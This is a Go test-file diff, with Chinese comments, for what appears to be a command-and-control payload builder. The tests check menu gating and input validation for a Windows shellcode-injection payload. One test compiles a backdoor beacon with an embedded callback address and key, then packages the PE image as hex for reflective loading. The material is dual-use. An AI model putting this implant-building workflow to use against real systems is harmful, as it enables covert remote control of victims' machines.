@@ -2,7 +2,9 @@ package main
 
 import (
 	"context"
+	"crypto/sha256"
 	"encoding/base64"
+	"encoding/hex"
 	"encoding/json"
 	"os"
 	"path/filepath"
@@ -344,4 +346,183 @@ func envLast(env []string, key string) string {
 		}
 	}
 	return value
+}
+
+// findPayloadOption 在载荷生成段里按 value 找选项（含被禁用的）。
+func findPayloadOption(section *pb.BuilderSection, value string) *pb.BuilderOption {
+	if section == nil {
+		return nil
+	}
+	for _, opt := range section.GetOptions() {
+		if opt.GetValue() == value {
+			return opt
+		}
+	}
+	return nil
+}
+
+// TestBuilderMenuShellcodeOption 校验注入/克隆载荷（windows_shellcode）的菜单口径：
+// 仅 windows/amd64 目标可用；其它目标置灰且给出可读原因。
+func TestBuilderMenuShellcodeOption(t *testing.T) {
+	b := newPayloadBuilder(builderConfig{
+		BeaconSrc: testBeaconSrc(t),
+		WorkDir:   t.TempDir(),
+	}, strings.Repeat("ab", 32), "10.0.0.9:27901")
+
+	win, err := b.menu("windows", "amd64")
+	if err != nil {
+		t.Fatalf("取 windows 菜单失败：%v", err)
+	}
+	if err := workersdk.ValidateBuilderMenu(win); err != nil {
+		t.Fatalf("windows 菜单不合规：%v", err)
+	}
+	opt := findPayloadOption(win.GetPayloadGeneration(), payloadWindowsShellcode)
+	if opt == nil {
+		t.Fatalf("菜单里没有 %s 选项", payloadWindowsShellcode)
+	}
+	if !opt.GetEnabled() {
+		t.Fatalf("windows/amd64 目标必须启用注入载荷：%+v", opt)
+	}
+
+	linuxMenu, err := b.menu("linux", "amd64")
+	if err != nil {
+		t.Fatalf("取 linux 菜单失败：%v", err)
+	}
+	if err := workersdk.ValidateBuilderMenu(linuxMenu); err != nil {
+		t.Fatalf("linux 菜单不合规：%v", err)
+	}
+	opt = findPayloadOption(linuxMenu.GetPayloadGeneration(), payloadWindowsShellcode)
+	if opt == nil {
+		t.Fatalf("菜单里没有 %s 选项", payloadWindowsShellcode)
+	}
+	if opt.GetEnabled() {
+		t.Fatal("非 windows/amd64 目标不应启用注入载荷")
+	}
+	if opt.GetDisabledReason() == "" {
+		t.Fatal("置灰的选项必须给出可读原因")
+	}
+}
+
+// TestGenerateWindowsShellcodeRejects 校验注入载荷生成在编译前的前置校验：
+// 目标平台不符、缺常驻推送凭据、缺回连地址都必须直接拒绝（不产生编译产物）。
+func TestGenerateWindowsShellcodeRejects(t *testing.T) {
+	dir := t.TempDir()
+	led := newLedger()
+	svc := &service{led: led, sdkConfigPath: filepath.Join(dir, "listener_sdk.json")}
+	impl := &lateralService{service: svc}
+	ctx := context.Background()
+
+	base := func() *pb.GeneratePayloadReq {
+		return &pb.GeneratePayloadReq{
+			Payload: payloadWindowsShellcode, Os: "windows", Arch: "amd64",
+			Fileworker: "file-1",
+			PushGrants: &pb.ArtifactPushGrants{
+				BeaconAddr:          "127.0.0.1:27001",
+				TrojanCredential:    strings.Repeat("ab", 16),
+				ShellcodeCredential: strings.Repeat("cd", 16),
+			},
+		}
+	}
+
+	// 目标平台不符：载荷菜单项在 linux 上不可用，应在菜单校验阶段被拒。
+	svc.builder = newPayloadBuilder(builderConfig{
+		BeaconSrc: testBeaconSrc(t), WorkDir: t.TempDir(),
+	}, strings.Repeat("ab", 32), "10.0.0.9:27901")
+	req := base()
+	req.Os = "linux"
+	rsp, err := impl.GeneratePayload(ctx, req)
+	if err != nil {
+		t.Fatalf("gRPC error 应当为 nil：%v", err)
+	}
+	if rsp.GetOk() {
+		t.Fatal("linux 目标不应生成 windows 注入载荷")
+	}
+	if !strings.Contains(rsp.GetMessage(), payloadWindowsShellcode) {
+		t.Fatalf("拒绝原因应指明载荷类型：%q", rsp.GetMessage())
+	}
+
+	// 缺常驻推送凭据：注入依赖那一份对象，必须拒绝。
+	req = base()
+	req.PushGrants.ShellcodeCredential = ""
+	rsp, _ = impl.GeneratePayload(ctx, req)
+	if rsp.GetOk() {
+		t.Fatal("缺 shellcode 推送凭据应当被拒绝")
+	}
+	if !strings.Contains(rsp.GetMessage(), "shellcode_credential") {
+		t.Fatalf("拒绝原因应指明缺少的凭据：%q", rsp.GetMessage())
+	}
+
+	// 缺回连地址：注入实例连不上监听器，编译前就该拒绝。
+	svc.builder = newPayloadBuilder(builderConfig{
+		BeaconSrc: testBeaconSrc(t), WorkDir: t.TempDir(),
+	}, strings.Repeat("ab", 32), "")
+	rsp, _ = impl.GeneratePayload(ctx, base())
+	if rsp.GetOk() {
+		t.Fatal("缺回连地址应当被拒绝")
+	}
+	if !strings.Contains(rsp.GetMessage(), "public_addr") {
+		t.Fatalf("拒绝原因应指明回连地址：%q", rsp.GetMessage())
+	}
+}
+
+// TestBuildWindowsShellcodeProducesHex 校验注入载荷的真实生成链路：
+// 编译 windows/amd64 后门（内嵌回连地址/PSK/独立 beacon_id）→ 整份 PE 映像转
+// hex 文本（后门取件时按 sha256 校验、解码后按 PE 反射加载的就是这份数据）。
+//
+// 需要后门源码树与 Go 工具链，缺一即跳过；-short 模式也跳过（真实编译较慢）。
+func TestBuildWindowsShellcodeProducesHex(t *testing.T) {
+	if testing.Short() {
+		t.Skip("-short 模式跳过真实编译/转换用例")
+	}
+	b := newPayloadBuilder(builderConfig{
+		BeaconSrc: testBeaconSrc(t),
+		WorkDir:   t.TempDir(),
+	}, strings.Repeat("ab", 32), "10.0.0.9:27901")
+	beaconID := strings.Repeat("12", 16)
+	leaf := &leafConfig{
+		PSK:          strings.Repeat("ef", 32),
+		ListenerAddr: "10.0.0.9:27901",
+		BeaconID:     beaconID,
+	}
+	built, err := b.compile(context.Background(), "windows", "amd64", []string{compileTrimpath}, leaf)
+	if err != nil {
+		t.Fatalf("编译 windows 后门失败：%v", err)
+	}
+	defer os.RemoveAll(built.dir)
+
+	// 注入的配置里必须带独立 beacon_id：否则注入实例与在跑后门同 id。
+	raw, err := os.ReadFile(built.path)
+	if err != nil {
+		t.Fatalf("读取编译产物失败：%v", err)
+	}
+	blob, _ := json.Marshal(leaf)
+	if !strings.Contains(string(raw), base64.StdEncoding.EncodeToString(blob)) {
+		t.Fatal("编译产物里没有注入的配置（beacon_id / listener_addr）")
+	}
+
+	sc, err := buildWindowsShellcode(built.path)
+	if err != nil {
+		t.Fatalf("生成注入载荷失败：%v", err)
+	}
+	if !strings.HasSuffix(sc.filename, ".hex") {
+		t.Fatalf("产物文件名不符：%q", sc.filename)
+	}
+	if sc.sizeBytes != int64(len(sc.data)) || sc.sizeBytes < 1024 {
+		t.Fatalf("产物大小不自洽：sizeBytes=%d len(data)=%d", sc.sizeBytes, len(sc.data))
+	}
+	sum := sha256.Sum256(sc.data)
+	if hex.EncodeToString(sum[:]) != sc.sha256 {
+		t.Fatal("产物 sha256 与内容不一致")
+	}
+	decoded, err := hex.DecodeString(string(sc.data))
+	if err != nil || len(decoded) == 0 {
+		t.Fatalf("产物不是合法 hex 文本：%v len=%d", err, len(decoded))
+	}
+	// 注入载荷是整份 PE 映像的 hex 文本：解码后必须是 MZ 开头。
+	if len(decoded) < 2 || decoded[0] != 'M' || decoded[1] != 'Z' {
+		t.Fatal("注入载荷解码后不是 PE 映像（MZ 头缺失）")
+	}
+	if !strings.Contains(string(decoded), base64.StdEncoding.EncodeToString(blob)) {
+		t.Fatal("注入载荷里没有编译期配置")
+	}
 }
